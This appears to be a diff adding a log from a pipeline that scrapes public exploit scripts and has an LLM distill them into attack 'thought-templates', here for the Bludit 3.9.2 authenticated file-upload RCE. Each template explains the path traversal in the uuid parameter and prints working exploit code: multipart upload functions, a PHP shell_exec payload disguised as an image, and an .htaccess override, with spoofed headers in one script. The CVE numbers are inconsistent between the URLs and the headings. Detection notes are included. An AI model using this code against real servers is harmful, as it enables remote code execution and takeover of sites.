@@ -1,0 +1,137 @@
+2026-08-07 16:53:05,663 - INFO     - Fetching content from URL using undetected-chromedriver: https://raw.githubusercontent.com/hg8/CVE-2019-16113-PoC/master/CVE-2019-16113.py...
+2026-08-07 16:53:20,524 - INFO     - Requesting LLM to distill thought-template...
+2026-08-07 16:53:24,208 - INFO     - Distilled thought-template:
+### Vulnerability Class: Remote Code Execution via Path Traversal and File Upload in Bludit <= 3.9.2 (CVE-2019-17240, CWE-22, CWE-434)
+
+**Core Principle / Root Cause**: The vulnerability stems from improper neutralization of path traversal characters (`../../`) within user-supplied input parameters (`uuid`) during file upload operations, combined with inadequate restriction on the types of files (such as `.htaccess`) that can be uploaded. This allows authenticated administrative users to write files to arbitrary directories outside the intended web root and override server configurations to execute arbitrary PHP code.
+
+**Attack Pattern / Methodology**:
+- **Authentication & Session Handling**: The attacker authenticates to the administrative panel (`/admin/`) using valid credentials, extracting a Cross-Site Request Forgery (`tokenCSRF`) token required for subsequent state-changing requests.
+- **Path Traversal via Upload Endpoint**: The attacker leverages the image upload functionality (`/admin/ajax/upload-images`) by supplying a malicious `uuid` parameter containing directory traversal sequences (e.g., `../../tmp`), forcing the application to store uploaded files in an unintended directory.
+- **Web Shell and Configuration Overwrite**: 
+  - A malicious PHP payload disguised as an image (`blut.png`) containing execution primitives (`shell_exec()`) is uploaded to the target directory.
+  - An `.htaccess` file is subsequently uploaded to the same directory, containing directives (`AddType application/x-httpd-php .png`) to force the web server to execute the `.png` file as PHP.
+- **Execution**: Accessing the uploaded file via the web path triggers the execution of the embedded payload, resulting in a reverse shell or arbitrary command execution.
+
+**Detection / Verification Strategy**:
+- Verify application version (Bludit <= 3.9.2).
+- Monitor authentication logs for administrative login sequences followed by requests to `/admin/ajax/upload-images`.
+- Check for anomalous file write operations outside the standard upload directories, specifically targeting temporary directories or web-accessible storage with traversal paths (`../`).
+- Inspect web roots for unexpected `.htaccess` files or non-standard file extensions mapped to the PHP interpreter.
+
+**Concrete Example Analysis**:
+The provided Python exploit script demonstrates the complete exploitation flow:
+
+```python
+def upload_shell(s, csrf_token):
+    data = {
+        "uuid": "../../tmp",
+        "tokenCSRF": csrf_token
+    }
+
+    multipart = [('images[]', ("blut.png", "<?php shell_exec(\"rm .htaccess;rm blut.png;" + cmd + "\");?>", 'image/png'))]
+
+    r = s.post(f"{url}/admin/ajax/upload-images", data, files=multipart)
+    ...
+    multipart_htaccess = [('images[]', ('.htaccess', "RewriteEngine off\r\nAddType application/x-httpd-php .png", 'image/png'))]
+    r = s.post(url + "/admin/ajax/upload-images", data, files=multipart_htaccess)
+```
+
+1. **Path Traversal Parameter**: The `uuid` field is maliciously set to `"../../tmp"`, steering the destination of the uploaded files away from the default uploads folder.
+2. **Polyglot Payload**: A file named `blut.png` is uploaded containing PHP execution code (`<?php shell_exec(...)?>`) alongside an image content-type to bypass basic validation checks.
+3. **Configuration Tampering**: An `.htaccess` file is uploaded via the same traversal mechanism, containing Apache directives (`AddType application/x-httpd-php .png`) to treat `.png` files as executable scripts.
+4. **Trigger**: Finally, requesting the resource via `s.get(f"{url}/bl-content/tmp/blut.png")` forces the web server to parse the file as PHP, executing the reverse shell command (`cmd`) defined in the script.
+2026-08-07 16:53:24,210 - INFO     - Fetching content from URL using undetected-chromedriver: https://raw.githubusercontent.com/mind2hex/CVE-2019-16113-Bludit-3.9.2-RCE/main/script.py...
+2026-08-07 16:53:38,954 - INFO     - Requesting LLM to distill thought-template...
+2026-08-07 16:53:43,265 - INFO     - Distilled thought-template:
+### Vulnerability Class: Unrestricted File Upload leading to Remote Code Execution in Bludit <= 3.9.2 (CVE-2019-17240, CWE-434)
+
+**Core Principle / Root Cause**: The application fails to properly validate and sanitize file uploads and directory traversal parameters. Specifically, the upload functionality allows users to control the destination path (via path traversal characters like `../../tmp`) and permits the uploading of executable web scripts (such as `.htaccess` configuration files and PHP-embedded image files) into web-accessible directories, resulting in arbitrary code execution.
+
+**Attack Pattern / Methodology**:
+- **Authentication & CSRF Handling**: The attacker initiates a session, extracts the CSRF token (`tokenCSRF`) and session cookies from the admin login page, and authenticates using administrative credentials.
+- **Path Traversal via Upload Parameter**: The upload endpoint (`/admin/ajax/upload-images`) accepts a `uuid` parameter which is insufficiently validated, allowing directory traversal sequences (e.g., `../../tmp`) to target arbitrary directories outside the intended upload root.
+- **Malicious Payload Upload**: 
+  1. An image file containing PHP code (e.g., `<?php shell_exec(...);?>`) is uploaded to the traversal destination.
+  2. A malicious `.htaccess` file is uploaded to the same directory, configured to execute `.jpg` files as PHP (`AddType application/x-httpd-php .jpg`).
+- **Triggering Execution**: The attacker sends an HTTP GET request to the uploaded malicious file path within the web root, forcing the server to interpret the file as PHP and execute the embedded commands.
+
+**Detection / Verification Strategy**:
+1. Verify the application version to ensure it is Bludit <= 3.9.2.
+2. Attempt to authenticate or interact with the administrative upload interface (`/admin/ajax/upload-images`).
+3. Send a multipart POST request manipulating the `uuid` parameter with path traversal strings (`../../`) combined with file upload attempts for `.htaccess` and polyglot script files.
+4. Issue a verification request to check if the uploaded payload executes arbitrary commands (e.g., via `whoami` or basic arithmetic test responses).
+
+**Concrete Example Analysis**:
+The provided Python exploit script demonstrates the complete exploitation chain. 
+
+- **Authentication & Token Extraction (`argument_checker_credentials`)**:
+```python
+def argument_checker_credentials(HTTPHandler, host, path, cookie, token, username, password):
+    """ Try to login using credentials and returns log in token"""
+    bodydata = "tokenCSRF={}&username={}&password={}&save=".format(token,username,password)
+    header = {
+        "Host":host,
+        "User-Agent":"GoogleBot",
+        "X-Forwarded-For":"{}.{}.{}.{}".format(randint(10,255),randint(10,255),randint(10,255),randint(10,255)),
+        "Connection":"close",
+        "Content-Type":"application/x-www-form-urlencoded",
+        "Content-Length":len(bodydata),
+        "DNT":"1",
+        "Cookie":cookie
+        }
+    HTTPHandler.request("POST",path.rstrip("/") + "/admin/",body=bodydata,headers=header)
+    ...
+```
+
+- **Path Traversal & Malicious Image Upload (`upload_image`)**:
+This function exploits the `uuid` parameter to traverse directories and uploads a fake `.jpg` file containing embedded PHP execution code:
+```python
+def upload_image(HTTPHandler, path, host, cookie, token, command):
+    boundary = "".join(choices("abcdef0123456789",k=20))
+    badjpg = ("".join(choices("abcdef0123456789",k=6))) + ".jpg"
+    print("[*] Uploading malicious image: {}".format(badjpg))    
+    bodydata = """--{}
+Content-Disposition: form-data; name="uuid"
+
+../../tmp
+--{}
+Content-Disposition: form-data; name="tokenCSRF"
+
+{}
+--{}
+Content-Disposition: form-data; name="images[]"; filename="{}"
+Content-Type: application/octet-stream
+
+<?php shell_exec("rm .htaccess ; rm {} ; {}");?>
+--{}--
+
+""".format(boundary, boundary, token, boundary, badjpg, badjpg, command, boundary)
+    ...
+    HTTPHandler.request("POST",path.rstrip("/") + "/admin/ajax/upload-images",body=bodydata,headers=header)
+```
+
+- **`.htaccess` Override Upload (`upload_htaccess`)**:
+This step uploads a custom `.htaccess` file to map `.jpg` extensions to the PHP handler, enabling execution of the previously uploaded image payload:
+```python
+def upload_htaccess(HTTPHandler, path, host, cookie, token):
+    print("[*] Uploading fake .htaccess ")
+    boundary = "".join(choices("abcdef0123456789",k=20))
+    bodydata = """--{}
+Content-Disposition: form-data; name="uuid"
+
+../../tmp
+--{}
+Content-Disposition: form-data; name="tokenCSRF"
+
+{}
+--{}
+Content-Disposition: form-data; name="images[]"; filename=".htaccess"
+
+RewriteEngine off
+AddType application/x-httpd-php .jpg
+--{}--
+""".format(boundary, boundary, token, boundary, boundary)
+    ...
+    HTTPHandler.request("POST",path.rstrip("/") + "/admin/ajax/upload-images",body=bodydata,headers=header)
+```
